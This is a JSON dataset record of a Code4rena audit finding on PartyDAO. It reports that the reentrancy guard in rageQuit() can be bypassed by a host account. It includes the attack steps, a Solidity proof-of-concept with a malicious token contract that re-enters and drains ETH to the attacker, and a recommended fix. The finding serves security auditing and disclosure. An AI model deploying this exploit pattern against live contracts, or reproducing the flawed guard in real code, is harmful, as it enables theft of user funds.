@@ -1,0 +1,114 @@
+{
+  "assignment": {
+    "category": "reentrancy",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "reentrancy.cross_contract_reentrancy"
+    ],
+    "subcategory": "cross_contract_reentrancy"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\nThe reentrancy guard present in the `rageQuit()` function can be bypassed by host accounts, leading to reentrancy attack vectors and loss of funds.\n\nThe new `rageQuit()` function can be used by party members to exit their position and obtain their share of the tokens held by the party contract. In order to prevent function reentrancy while sending ETH or transferring ERC20 tokens, the implementation reuses the `rageQuitTimestamp` variable as a guard to check if the function is being called again while executing.\n\n<https://github.com/code-423n4/2023-05-party/blob/main/contracts/party/PartyGovernanceNFT.sol#L293-L353>\n\n```solidity\n293:     function rageQuit(\n294:         uint256[] calldata tokenIds,\n295:         IERC20[] calldata withdrawTokens,\n296:         address receiver\n297:     ) external {\n298:         // Check if ragequit is allowed.\n299:         uint40 currentRageQuitTimestamp = rageQuitTimestamp;\n300:         if (currentRageQuitTimestamp != ENABLE_RAGEQUIT_PERMANENTLY) {\n301:             if (\n302:                 currentRageQuitTimestamp == DISABLE_RAGEQUIT_PERMANENTLY ||\n303:                 currentRageQuitTimestamp < block.timestamp\n304:             ) {\n305:                 revert CannotRageQuitError(currentRageQuitTimestamp);\n306:             }\n307:         }\n308: \n309:         // Used as a reentrancy guard. Will be updated back after ragequit.\n310:         delete rageQuitTimestamp;\n             \n             ...\n             \n349:         // Update ragequit timestamp back to before.\n350:         rageQuitTimestamp = currentRageQuitTimestamp;\n351: \n352:         emit RageQuit(tokenIds, withdrawTokens, receiver);\n353:     }\n```\n\nThe implementation deletes the value of `rageQuitTimestamp` (which sets it to zero) in line 310. The intention is to use this variable to prevent reentrancy, as setting it to zero will block any call due to the check in line 303, `block.timestamp` will be greater than zero and will lead to the revert in line 305. After NFTs are burned and tokens are transferred, the function restores the original value in line 350.\n\nThis reentrancy guard can still be bypassed using `setRageQuit()`. If execution control is transferred to the attacker, then the attacker can call `setRageQuit()` to reset the value to anything greater than `block.timestamp`, allowing the reentrancy on the `rageQuit()` function. Note that this would require the attacker to be a party host or be in complicity with a party host.\n\nThe general scenario to trigger the reentrancy is as follows:\n\n1.  User calls `rageQuit()`.\n2.  ETH or ERC20 transfers control to the attacker. This can be in different forms:\n    *   ETH transfers to contracts that invoke the `receive()` or `fallback()` function.\n    *   Variations of the ERC20 tokens that have callbacks during transfers (e.g. ERC777)\n    *   Poisoned ERC20 implementation that receives control during the `transfer()` call itself.\n3.  Attacker resets the `rageQuitTimestamp` by calling `setRageQuit(block.timestamp + 1)`.\n4.  Attacker reenters the `rageQuit()` function.\n\nThe issue can be exploited to disable the reentrancy guard in the `rageQuit()` function, leading to further attacks. We will explore a scenario of potential loss of funds in the next section.\n\n### Proof of Concept\n\nThe following is an adaptation of the test `testRageQuit_cannotReenter()` present in the PartyGovernanceNFT.t.sol test suite, with minimal variations to enable the described attack.\n\nNote: the snippet shows only the relevant code for the test. Full test file can be found [here](https://gist.github.com/romeroadrian/9a9868c7c3f540811eff6853db14bfc6).\n\n```solidity\nfunction test_PartyGovernanceNFT_ReentrancyAttack() external {\n   address alice = makeAddr(\"alice\");\n   address host = makeAddr(\"host\");\n\n   (Party party, , ) = partyAdmin.createParty(\n      partyImpl,\n      PartyAdmin.PartyCreationMinimalOptions({\n            host1: address(this),\n            host2: host,\n            passThresholdBps: 5100,\n            totalVotingPower: 100,\n            preciousTokenAddress: address(toadz),\n            preciousTokenId: 1,\n            rageQuitTimestamp: 0,\n            feeBps: 0,\n            feeRecipient: payable(0)\n      })\n   );\n\n   vm.prank(address(this));\n   party.setRageQuit(uint40(block.timestamp) + 1);\n\n   // Mint voting NFTs, alice and host have both 50%\n   vm.prank(address(partyAdmin));\n   uint256 aliceTokenId = party.mint(alice, 50, alice);\n   vm.prank(address(partyAdmin));\n   uint256 hostTokenId = party.mint(host, 50, host);\n\n   // Host (attacker) deploys malicious ReenteringContract\n   ReenteringContract reenteringContract = new ReenteringContract(party, hostTokenId, host);\n\n   // Host sends his NFT to the contract\n   vm.prank(host);\n   party.transferFrom(host, address(reenteringContract), hostTokenId);\n\n   // Host transfer host feature to contract\n   vm.prank(host);\n   party.abdicateHost(address(reenteringContract));\n\n   // Simulate there is 1 ETH in the party\n   vm.deal(address(party), 1 ether);\n\n   // Alice decides to rage quit\n\n   IERC20[] memory tokens = new IERC20[](2);\n   tokens[0] = IERC20(address(reenteringContract));\n   tokens[1] = IERC20(ETH_ADDRESS);\n\n   uint256[] memory tokenIds = new uint256[](1);\n   tokenIds[0] = aliceTokenId;\n\n   vm.prank(alice);\n   party.rageQuit(tokenIds, tokens, alice);\n\n   // Alice has 0 ETH while the host (attacker) has all the funds\n   assertEq(alice.balance, 0);\n   assertEq(host.balance, 1 ether);\n}\n\ncontract ReenteringContract is ERC721Receiver {\n    Party party;\n    uint256 tokenId;\n    address attacker;\n\n    constructor(Party _party, uint256 _tokenId, address _attacker) {\n        party = _party;\n        tokenId = _tokenId;\n        attacker = _attacker;\n    }\n\n    function balanceOf(address) external returns (uint256) {\n        return 1337;\n    }\n\n    function transfer(address, uint256) external returns (bool) {\n        // Disable reentrancy guard\n        party.setRageQuit(uint40(block.timestamp + 1));\n\n        // Return host to attacker\n        party.abdicateHost(attacker);\n\n        // Execute attack\n        IERC20[] memory tokens = new IERC20[](1);\n        tokens[0] = IERC20(0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE);\n        uint256[] memory tokenIds = new uint256[](1);\n        tokenIds[0] = tokenId;\n        party.rageQuit(tokenIds, tokens, address(this));\n        return true;\n    }\n\n    fallback() external payable {\n        // sends funds to attacker\n        payable(attacker).transfer(address(this).balance);\n    }\n}\n```\n\n### Recommendation\n\nImplement a reentrancy guard using a dedicated variable that acts as the flag, such as the one available in the [OpenZeppelin contracts library](https://docs.openzeppelin.com/contracts/4.x/api/security#ReentrancyGuard).\n\nAlternatively, if the intention is to reuse the same `rageQuitTimestamp` variable, set it temporarily to  `DISABLE_RAGEQUIT_PERMANENTLY` instead of zero. This will prevent calling `setRageQuit()` to reset the `rageQuitTimestamp` variable while also blocking calls to `rageQuit()`.\n\n### Assessed type\n\nReentrancy\n\n**[cccz (judge) decreased severity to Medium and commented](https://github.com/code-423n4/2023-05-party-findings/issues/13#issuecomment-1569494102):**\n > This attack scenario requires the victim to add malicious ERC20 tokens to the withdrawTokens parameter, and since this is not directly compromising user assets (which requires certain external requirements), consider M.\n\n**[0xble (Party) confirmed](https://github.com/code-423n4/2023-05-party-findings/issues/13#issuecomment-1572312651)**\n\n*Note: for full discussion, see [here](https://github.com/code-423n4/2023-05-party-findings/issues/13).*\n\n***\n\n",
+    "contest_id": "245",
+    "contest_link": "https://code4rena.com/reports/2023-05-party",
+    "contest_prize_txt": "$17,050 USDC",
+    "finders_count": 5,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2023-05-party-findings/issues/13",
+    "id": "20143",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "d3e4"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0x52"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "gjaldon"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hansfriese"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "adriro"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Reentrancy"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "153",
+    "protocol_name": "PartyDAO",
+    "protocols_protocol": {
+      "name": "PartyDAO",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Launchpad"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Payments"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "m-06-reentrancy-guard-in-ragequit-can-be-bypassed-code4rena-partydao-party-dao-invitational-git",
+    "source_link": "https://code4rena.com/reports/2023-05-party",
+    "sponsor_link": "",
+    "sponsor_name": "PartyDAO",
+    "summary": "\nThe `rageQuit()` function in the PartyGovernanceNFT contract allows party members to exit their position and obtain their share of the tokens held by the party contract. To prevent function reentrancy while sending ETH or transferring ERC20 tokens, the implementation uses the `rageQuitTimestamp` variable as a guard to check if the function is being called again while executing. However, a bug in the implementation allows the reentrancy guard to be bypassed by host accounts, leading to reentrancy attack vectors and loss of funds. \n\nThe `rageQuitTimestamp` variable is set to zero in line 310, which blocks any call due to the check in line 303, `block.timestamp` will be greater than zero and will lead to the revert in line 305. After NFTs are burned and tokens are transferred, the function restores the original value in line 350. This allows an attacker to call `setRageQuit()` to reset the value to anything greater than `block.timestamp`, allowing the reentrancy on the `rageQuit()` function. \n\nThe general scenario to trigger the reentrancy is as follows: \n1. User calls `rageQuit()`.\n2. ETH or ERC20 transfers control to the attacker. \n3. Attacker resets the `rageQuitTimestamp` by calling `setRageQuit(block.timestamp + 1)`.\n4. Attacker reenters the `rageQuit()` function.\n\nThe issue can be exploited to disable the reentrancy guard in the `rageQuit()` function, leading to further attacks. To mitigate this issue, it is recommended to implement a reentrancy guard using a dedicated variable that acts as the flag, such as the one available in the OpenZeppelin contracts library. Alternatively, the `rageQuitTimestamp` variable can be temporarily set to `DISABLE_RAGEQUIT_PERMANENTLY` instead of zero. This will prevent calling `setRageQuit()` to reset the `rageQuitTimestamp` variable while also blocking calls to `rageQuit()`.",
+    "title": "[M-06] Reentrancy guard in `rageQuit()` can be bypassed"
+  }
+}
